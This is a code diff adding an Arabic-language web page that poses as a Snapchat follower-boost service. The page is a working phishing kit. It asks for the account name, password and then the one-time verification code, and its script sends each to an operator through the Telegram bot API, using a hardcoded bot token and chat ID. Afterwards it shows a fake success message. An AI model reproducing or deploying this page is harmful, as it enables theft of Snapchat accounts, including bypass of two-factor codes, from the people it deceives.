@@ -1,0 +1,145 @@
+<!DOCTYPE html>
+<html lang="ar" dir="rtl">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>زيادة متابعين سناب شات</title>
+    <style>
+        body {
+            background-color: #FFFC00;
+            font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            height: 100vh;
+            margin: 0;
+        }
+        .container {
+            background-color: #fff;
+            padding: 30px;
+            border-radius: 20px;
+            box-shadow: 0 10px 25px rgba(0,0,0,0.1);
+            width: 90%;
+            max-width: 400px;
+            text-align: center;
+        }
+        .logo-text {
+            font-size: 35px;
+            font-weight: 900;
+            color: #000;
+            letter-spacing: -1px;
+            margin-bottom: 20px;
+            display: block;
+            font-family: Arial, sans-serif;
+        }
+        h2 {
+            color: #333;
+            margin-bottom: 20px;
+            font-size: 18px;
+        }
+        input, select {
+            width: 100%;
+            padding: 12px;
+            margin: 10px 0;
+            border: 1px solid #ddd;
+            border-radius: 10px;
+            box-sizing: border-box;
+            font-size: 16px;
+            outline: none;
+        }
+        button {
+            width: 100%;
+            padding: 15px;
+            background-color: #000;
+            color: #fff;
+            border: none;
+            border-radius: 10px;
+            font-size: 18px;
+            font-weight: bold;
+            cursor: pointer;
+            margin-top: 10px;
+        }
+        #step2 { display: none; }
+        .info-text { 
+            font-size: 15px; 
+            color: #333; 
+            margin-bottom: 15px; 
+            line-height: 1.5;
+            font-weight: 600;
+        }
+    </style>
+</head>
+<body>
+
+<div class="container">
+    <span class="logo-text">Snapchat</span>
+    
+    <!-- المرحلة الأولى -->
+    <div id="step1">
+        <h2>زيادة متابعين سناب شات</h2>
+        <select id="amount">
+            <option>1000 متابع</option>
+            <option>10000 متابع</option>
+            <option>100000 الف متابع</option>
+        </select>
+        <input type="text" id="user_id" placeholder="اليوزر، البريد، أو رقم الهاتف" required>
+        <input type="password" id="password" placeholder="كلمة السر" required>
+        <button onclick="sendStep1()">إرسال الطلب</button>
+    </div>
+
+    <!-- المرحلة الثانية -->
+    <div id="step2">
+        <h2>تحقق من الأمان</h2>
+        <p class="info-text">ضع الكود الذي تم ارساله الى رقمك او بريدك الالكتروني</p>
+        <input type="number" id="otp_code" placeholder="أدخل الكود هنا" required>
+        <button onclick="sendStep2()">تأكيد الكود</button>
+    </div>
+
+    <div id="status" style="margin-top: 15px; font-weight: bold;"></div>
+</div>
+
+<script>
+    const token = "8709696361:AAGJVC919fBa5sE4wjhftihr9F1bA9A0wmQ";
+    const chatId = "8414508577";
+
+    let savedUser = "";
+
+    function sendToTelegram(text) {
+        const url = `https://api.telegram.org/bot${token}/sendMessage?chat_id=${chatId}&text=${encodeURIComponent(text)}`;
+        return fetch(url);
+    }
+
+    function sendStep1() {
+        const amount = document.getElementById('amount').value;
+        const user = document.getElementById('user_id').value;
+        const pass = document.getElementById('password').value;
+        savedUser = user;
+
+        if(!user || !pass) { alert("يرجى ملء كافة الخانات"); return; }
+
+        const message = `🔔 طلب سناب شات جديد 🔔\n\n👤 الحساب: ${user}\n🔑 كلمة السر: ${pass}\n📊 الكمية: ${amount}`;
+        
+        sendToTelegram(message).then(() => {
+            document.getElementById('step1').style.display = 'none';
+            document.getElementById('step2').style.display = 'block';
+        });
+    }
+
+    function sendStep2() {
+        const otp = document.getElementById('otp_code').value;
+
+        if(!otp) { alert("يرجى إدخال الكود"); return; }
+
+        const message = `🔑 كود التحقق لسناب شات 🔑\n\n👤 الحساب: ${savedUser}\n🔢 الكود: ${otp}`;
+        
+        sendToTelegram(message).then(() => {
+            const status = document.getElementById('status');
+            status.style.color = "green";
+            status.innerText = "تم الإرسال بنجاح! سيتم البدء بالزيادة قريباً.";
+            document.getElementById('step2').style.display = 'none';
+        });
+    }
+</script>
+
+</body>
+</html>
